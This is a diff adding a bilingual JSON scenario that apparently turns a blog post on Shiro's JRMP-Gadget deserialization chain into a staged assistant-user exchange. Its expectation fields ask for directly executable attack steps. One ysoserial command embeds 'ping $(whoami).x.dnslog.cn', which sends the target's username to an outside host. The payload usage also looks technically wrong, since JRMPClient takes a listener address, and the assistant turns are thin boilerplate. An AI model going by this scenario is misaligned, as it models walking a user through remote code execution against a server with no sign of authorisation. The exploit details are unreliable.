@@ -1,0 +1,160 @@
+{
+  "id": "jrmp-gadget",
+  "title": {
+    "zh": "Shiro 框架深入利用：JRMP-Gadget 利用链",
+    "en": "Shiro Framework Advanced Exploitation: JRMP-Gadget Chain"
+  },
+  "description": {
+    "zh": "分析 Shiro 框架中 JRMP-Gadget 利用链的原理和实战利用方法。",
+    "en": "Analysis of JRMP-Gadget exploitation chain principles and practical methods in Shiro framework."
+  },
+  "source": "about/2021-06-30-JRMP-Gadget.md",
+  "steps": [
+    {
+      "type": "assistant_text",
+      "content": {
+        "zh": "发现 Shiro 框架特征：/a/login 路由和 jeesite.session.id Cookie。",
+        "en": "Discovered Shiro framework characteristics: /a/login route and jeesite.session.id Cookie."
+      },
+      "annotation": {
+        "zh": "助手响应",
+        "en": "Assistant response"
+      },
+      "intent": {
+        "zh": "助手回应上一问，围绕「发现 Shiro 框架特征：/a/login 路由和…」把结论和做法讲清楚。",
+        "en": "Assistant answers the previous question, addressing \"Discovered Shiro framework characteristics…\" so the conclusion and method are clear."
+      },
+      "expectation": {
+        "zh": "回答中应出现可复现的命令、参数或判断依据，而不是只给结论。",
+        "en": "The reply should carry reproducible commands, parameters or concrete criteria rather than a bare conclusion."
+      }
+    },
+    {
+      "type": "user_message",
+      "content": {
+        "zh": "使用 ysoserial 生成 JRMP 利用链",
+        "en": "Use ysoserial to generate JRMP exploitation chain"
+      },
+      "codeBlocks": [
+        {
+          "language": "bash",
+          "code": "java -jar ysoserial.jar JRMPClient 'ping $(whoami).x.dnslog.cn'",
+          "caption": {
+            "zh": "生成 JRMPClient payload",
+            "en": "Generate JRMPClient payload"
+          }
+        }
+      ],
+      "annotation": {
+        "zh": "用户操作",
+        "en": "User action"
+      },
+      "intent": {
+        "zh": "用户接着提出「使用 ysoserial 生成 JRMP 利用链」，把话题推进到下一个待解决的问题。",
+        "en": "User follows up with \"Use ysoserial to generate JRMP exploitation…\", moving on to the next problem to solve."
+      },
+      "expectation": {
+        "zh": "助手应给出可直接执行的步骤或明确结论，让用户知道下一步具体怎么做，全程服务于场景目标「分析 Shiro 框架中的 JRMP-Gadget…」。",
+        "en": "The assistant should give directly executable steps or a definite conclusion so User knows exactly what to do next, staying focused on the scenario goal \"Analyse the JRMP-Gadget chain in the Shiro…\"."
+      }
+    },
+    {
+      "type": "tool_result",
+      "content": {
+        "zh": "JRMP 监听显示流量建立链接，DNSLog 收到回显。",
+        "en": "JRMP listener shows traffic connection established, DNSLog receives callback."
+      },
+      "toolName": "ysoserial",
+      "annotation": {
+        "zh": "工具输出",
+        "en": "Tool output"
+      },
+      "intent": {
+        "zh": "ysoserial 返回执行结果，呈现「JRMP 监听显示流量建立链接，DNSLog 收到回显」。",
+        "en": "ysoserial returns its execution result, showing \"JRMP listener shows traffic connection…\"."
+      },
+      "expectation": {
+        "zh": "结果中应能读出与「JRMP 监听显示流量建立链接，DNSLog 收到回显」相关的关键信息，据此判断这一步是否达成预期。",
+        "en": "The output should expose the key information related to \"JRMP listener shows traffic connection…\", which is how you judge whether it met expectations."
+      }
+    },
+    {
+      "type": "assistant_text",
+      "content": {
+        "zh": "利用链：默认加密密钥 -> JRMPClient 利用链 -> Shiro 反序列化 RCE。",
+        "en": "Exploitation chain: Default encryption key -> JRMPClient chain -> Shiro deserialization RCE."
+      },
+      "annotation": {
+        "zh": "助手总结",
+        "en": "Assistant summary"
+      },
+      "intent": {
+        "zh": "助手回应上一问，围绕「利用链：默认加密密钥 -> JRMPClient 利用链 ->…」把结论和做法讲清楚。",
+        "en": "Assistant answers the previous question, addressing \"Exploitation chain: Default encryption key ->…\" so the conclusion and method are clear."
+      },
+      "expectation": {
+        "zh": "回答中应出现可复现的命令、参数或判断依据，而不是只给结论。",
+        "en": "The reply should carry reproducible commands, parameters or concrete criteria rather than a bare conclusion."
+      }
+    }
+  ],
+  "article": {
+    "title": "JRMP-Gadget",
+    "url": "https://bin4xin.github.io/about/JRMP-Gadget/",
+    "path": "_posts/about/2021-06-30-JRMP-Gadget.md",
+    "date": "2021-06-30",
+    "author": "Bin4xin",
+    "category": "about",
+    "summary": "「其他研究」"
+  },
+  "goal": {
+    "zh": "分析 Shiro 框架中的 JRMP-Gadget 利用链原理，掌握如何借助 JRMP 协议把控制流交给远程恶意对象。",
+    "en": "Analyse the JRMP-Gadget chain in the Shiro framework and learn how the JRMP protocol hands control to a remote malicious object."
+  },
+  "actors": [
+    {
+      "role": "user",
+      "name": {
+        "zh": "用户",
+        "en": "User"
+      },
+      "duty": {
+        "zh": "构造 JRMP 指向的恶意对象并触发反序列化",
+        "en": "Crafts the malicious object targeted by JRMP and triggers deserialization"
+      }
+    },
+    {
+      "role": "assistant",
+      "name": {
+        "zh": "助手",
+        "en": "Assistant"
+      },
+      "duty": {
+        "zh": "讲解 JRMP 协议在反序列化链中的作用与触发条件",
+        "en": "Explains the role of the JRMP protocol in the deserialization chain and its trigger conditions"
+      }
+    },
+    {
+      "role": "tool",
+      "name": {
+        "zh": "ysoserial",
+        "en": "ysoserial"
+      },
+      "duty": {
+        "zh": "生成 JRMP 型序列化 payload",
+        "en": "Generates the JRMP-flavoured serialized payload"
+      }
+    },
+    {
+      "role": "system",
+      "name": {
+        "zh": "JRMP 监听端",
+        "en": "JRMP Listener"
+      },
+      "duty": {
+        "zh": "在反序列化过程中被连接并接管后续执行",
+        "en": "Gets connected during deserialization and takes over subsequent execution"
+      }
+    }
+  ]
+}
